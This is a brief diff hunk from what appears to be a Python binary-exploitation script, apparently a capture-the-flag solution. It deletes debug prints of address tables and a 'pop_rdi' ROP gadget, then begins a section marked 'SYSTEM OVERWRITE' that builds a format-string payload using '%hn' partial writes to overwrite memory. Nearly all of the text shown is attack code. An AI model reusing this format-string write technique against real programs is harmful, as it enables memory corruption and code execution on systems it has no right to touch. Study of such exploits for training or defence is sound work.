@@ -1280,11 +1280,7 @@ package4 = {
 }
 order4 = sorted(package4)
 
-print(package2)    
-print(order2)    
-print(package1)
-print(order1)
-print(hex(pop_rdi))
+
 ### SYSTEM OVERWRITE
 payload = b'A\n'
 payload += f'%{(order4[0]-12)% 0x10000}c%16$hn'.encode()
